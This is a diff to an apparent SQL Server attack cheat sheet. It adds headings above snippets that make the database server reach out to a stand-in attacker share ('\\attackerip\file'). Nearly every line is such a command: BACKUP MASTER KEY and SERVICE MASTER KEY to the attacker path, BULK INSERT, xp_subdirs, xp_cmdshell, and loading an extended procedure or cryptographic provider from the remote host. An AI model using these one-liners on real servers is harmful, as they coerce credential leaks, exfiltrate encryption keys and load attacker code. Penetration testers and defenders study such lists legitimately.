@@ -68,11 +68,13 @@ CREATE ASSEMBLY HelloWorld FROM '\\attackerip\file' WITH PERMISSION_SET = SAFE;
 GO
 </pre>
 
+**sp_addextendedproc**
 <pre>
 -- Add exteneded stored procedure
 sp_addextendedproc 'xp_hello','\\attackerip\file'
 </pre>
 
+**Create Certificate**
 <pre>
 -- Create Certificate
 CREATE CERTIFICATE testing123  
@@ -80,6 +82,7 @@ CREATE CERTIFICATE testing123
 GO  
 </pre>
 
+**Backup Certificate**
 <pre>
 -- Backup Certificate
 BACKUP CERTIFICATE test01 TO FILE = '\\attackerip\file'
@@ -89,6 +92,7 @@ BACKUP CERTIFICATE test01 TO FILE = '\\attackerip\file'
 go
 </pre>
 
+**BACKUP MASTER KEY**
 <pre>
 -- Backup to file - Master Key
 BACKUP MASTER KEY TO FILE = '\\attackerip\file'
@@ -96,6 +100,7 @@ BACKUP MASTER KEY TO FILE = '\\attackerip\file'
 GO
 </pre>
 
+**BACKUP SERVICE MASTER KEY**
 <pre>
 -- Backup to file - Service Master Key
 BACKUP SERVICE MASTER KEY TO FILE = '\\attackerip\file'
@@ -103,6 +108,7 @@ BACKUP SERVICE MASTER KEY TO FILE = '\\attackerip\file'
 go
 </pre>
 
+**RESTORE MASTER KEY**
 <pre>
 -- Restore from file - Master Key
 RESTORE MASTER KEY FROM FILE = '\\attackerip\file'
@@ -111,6 +117,7 @@ RESTORE MASTER KEY FROM FILE = '\\attackerip\file'
 go
 </pre>
 
+**RESTORE SERVICE MASTER KEY**
 <pre>
 -- Restore from file - Service Master Key
 RESTORE SERVICE MASTER KEY FROM FILE = '\\attackerip\file'
@@ -118,6 +125,7 @@ RESTORE SERVICE MASTER KEY FROM FILE = '\\attackerip\file'
 go
 </pre>
 
+**BULK INSERT - FROM**
 <pre>
 -- Read data from file - Bulk insert 1
 CREATE TABLE #TEXTFILE (column1 NVARCHAR(100))
@@ -125,6 +133,7 @@ BULK INSERT #TEXTFILE FROM '\\attackerip\file'
 DROP TABLE #TEXTFILE
 </pre>
 
+**BULK INSERT - WITH**
 <pre>
 -- Read data from file - Bulk insert 2
 CREATE TABLE #TEXTFILE (column1 NVARCHAR(100))
@@ -133,24 +142,28 @@ WITH (FORMATFILE = '\\testing21\file')
 DROP TABLE #TEXTFILE
 </pre>
 
+**sys.fn_xe_file_target_read_file**
 <pre>
 -- Read data from a file - fn_xe_file_target_read_file
 SELECT * FROM sys.fn_xe_file_target_read_file ('\\attackerip\file','\\attackerip\file',null,null)
 GO
 </pre>
 
+**sys.fn_get_audit_file**
 <pre>
 -- Read data from a file - fn_get_audit_file
 SELECT * FROM sys.fn_get_audit_file ('\\attackerip\file','\\attackerip\file',default,default);  
 GO  
 </pre>
 
+**CREATE SERVER AUDIT**
 <pre>
 -- Create Server Audit to File
 CREATE SERVER AUDIT TESTING TO FILE ( FILEPATH = '\\attackerip\file');
 GO
 </pre>
 
+**CREATE CRYPTOGRAPHIC PROVIDER**
 <pre>
 -- Install a cryptographic provider  
 sp_configure 'EKM provider enabled',1
@@ -160,17 +173,20 @@ CREATE CRYPTOGRAPHIC PROVIDER SecurityProvider FROM FILE = '\\attackerip\file';
 GO
 </pre>
 
+**CREATE EXTERNAL FILE FORMAT**
 <pre>
 -- External file format - Azure only
 CREATE EXTERNAL FILE FORMAT myfileformat WITH (FORMATFILE = '\\testing21\file');
 GO 
 </pre>
 
+**xp_subdirs**
 <pre>
 -- xp_subdirs
 xp_subdirs '\\attackerip\file'
 </pre>
 
+**xp_cmdshell **
 <pre>
 -- xp_cmdshell 
 xp_cmdshell 'dir \\attackerip\file'
